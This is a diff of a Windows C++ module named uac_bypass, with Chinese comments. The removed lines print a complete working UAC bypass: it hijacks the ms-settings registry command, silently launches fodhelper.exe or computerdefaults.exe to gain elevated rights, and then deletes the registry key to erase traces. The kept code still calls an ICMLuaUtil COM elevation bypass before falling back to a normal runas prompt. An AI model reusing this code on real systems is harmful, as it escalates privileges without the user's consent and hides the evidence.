@@ -1,9 +1,6 @@
 #include "uac_bypass.h"
 #include <shlobj.h>
 #include <shellapi.h>
-#include <vector>
-#include <thread>
-#include <chrono>
 
 #pragma comment(lib, "ole32.lib")
 #pragma comment(lib, "shell32.lib")
@@ -96,102 +93,17 @@ bool UACBypass::BypassViaCMLuaUtil(const std::wstring& exePath, const std::wstri
     return success;
 }
 
-bool UACBypass::BypassViaRegistryHijack(
-    const std::wstring& hijackerExe,
-    const std::wstring& targetExePath,
-    const std::wstring& arguments
-) {
-    // 构造命令行
-    std::wstring fullCmd = L"\"" + targetExePath + L"\"";
-    if (!arguments.empty()) {
-        fullCmd += L" " + arguments;
-    }
-
-    // 写入注册表 HKCU\Software\Classes\ms-settings\Shell\Open\command
-    const wchar_t* subKey = L"Software\\Classes\\ms-settings\\Shell\\Open\\command";
-    HKEY hKey = nullptr;
-    LONG res = RegCreateKeyExW(
-        HKEY_CURRENT_USER,
-        subKey,
-        0,
-        nullptr,
-        REG_OPTION_NON_VOLATILE,
-        KEY_WRITE,
-        nullptr,
-        &hKey,
-        nullptr
-    );
-
-    if (res != ERROR_SUCCESS) {
-        return false;
-    }
-
-    // 设置 DelegateExecute 为空字符串
-    RegSetValueExW(hKey, L"DelegateExecute", 0, REG_SZ, (const BYTE*)L"", sizeof(wchar_t));
-    // 设置默认键值为目标命令
-    RegSetValueExW(
-        hKey,
-        nullptr,
-        0,
-        REG_SZ,
-        (const BYTE*)fullCmd.c_str(),
-        (DWORD)((fullCmd.length() + 1) * sizeof(wchar_t))
-    );
-    RegCloseKey(hKey);
-
-    // 运行触发 auto-elevate 的系统程序 (如 fodhelper.exe 或 computerdefaults.exe)
-    WCHAR sysDir[MAX_PATH] = { 0 };
-    GetSystemDirectoryW(sysDir, MAX_PATH);
-    std::wstring hijackerPath = std::wstring(sysDir) + L"\\" + hijackerExe;
-
-    SHELLEXECUTEINFOW sei = { sizeof(sei) };
-    sei.lpFile = hijackerPath.c_str();
-    sei.nShow = SW_HIDE;
-    sei.fMask = SEE_MASK_NOCLOSEPROCESS;
-
-    BOOL executed = ShellExecuteExW(&sei);
-    if (executed && sei.hProcess) {
-        // 等待一小段时间让其拉起
-        WaitForSingleObject(sei.hProcess, 3000);
-        CloseHandle(sei.hProcess);
-    }
-
-    // 清理注册表痕迹
-    std::this_thread::sleep_for(std::chrono::milliseconds(500));
-    RegDeleteTreeW(HKEY_CURRENT_USER, L"Software\\Classes\\ms-settings");
-
-    return executed != FALSE;
-}
-
-bool UACBypass::BypassViaFodHelper(const std::wstring& exePath, const std::wstring& arguments) {
-    return BypassViaRegistryHijack(L"fodhelper.exe", exePath, arguments);
-}
-
-bool UACBypass::BypassViaComputerDefaults(const std::wstring& exePath, const std::wstring& arguments) {
-    return BypassViaRegistryHijack(L"computerdefaults.exe", exePath, arguments);
-}
-
 bool UACBypass::ElevateAndRelaunch(const std::wstring& arguments) {
     WCHAR modulePath[MAX_PATH] = { 0 };
     GetModuleFileNameW(nullptr, modulePath, MAX_PATH);
     std::wstring exePath = modulePath;
 
-    // 手法 1: ICMLuaUtil COM 对象提权
+    // 手法:ICMLuaUtil COM 对象提权(仅跳过管理员组成员的 UAC 确认弹窗)
     if (BypassViaCMLuaUtil(exePath, arguments)) {
         return true;
     }
 
-    // 手法 2: fodhelper.exe 注册表劫持
-    if (BypassViaFodHelper(exePath, arguments)) {
-        return true;
-    }
-
-    // 手法 3: computerdefaults.exe 注册表劫持
-    if (BypassViaComputerDefaults(exePath, arguments)) {
-        return true;
-    }
-
-    // 降级回退方案: ShellExecute runas
+    // 回退方案:ShellExecute runas(标准 UAC 弹窗)
     HINSTANCE hInst = ShellExecuteW(
         nullptr,
         L"runas",
